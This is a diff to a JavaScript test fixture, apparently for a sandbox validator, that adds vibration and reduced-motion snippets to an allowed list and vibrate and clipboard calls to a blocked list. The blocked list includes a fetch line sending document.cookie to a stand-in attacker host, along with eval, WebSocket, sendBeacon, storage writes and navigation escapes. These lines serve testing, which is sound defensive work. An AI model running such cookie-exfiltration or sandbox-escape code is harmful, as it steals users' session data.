@@ -18,11 +18,13 @@ const GOOD = [
   "const k='a';const o={a:1};function g(){return this[k]}",
   "const c=document.getElementById('c'),x=c.getContext('2d');(function f(){x.fillRect(0,0,9,9);requestAnimationFrame(f)})()",
   "let n=10;while(n-->0){}",
+  "if(navigator.vibrate){try{navigator.vibrate([18,40,18])}catch(e){}}", // a haptic tap is harmless
+  "window.matchMedia('(prefers-reduced-motion: reduce)').matches",
   "const s='fetch and localStorage and window.open are just words here'; el.textContent=s",
 ];
 const BAD = [
   "fetch('https://evil.example/?'+document.cookie)",
-  "new XMLHttpRequest()", "new WebSocket('wss://x')", "navigator.sendBeacon('/x')",
+  "new XMLHttpRequest()", "new WebSocket('wss://x')", "navigator.sendBeacon('/x')", "navigator['vibrate']([1])", "navigator.clipboard.writeText('x')",
   "eval('1')", "new Function('return 1')()", "setTimeout('alert(1)',10)",
   "localStorage.setItem('a','b')", "document.cookie='a=b'",
   "window.top.location='https://x'", "parent.postMessage('x','*')", "location.href='https://x'", "window.open('https://x')",
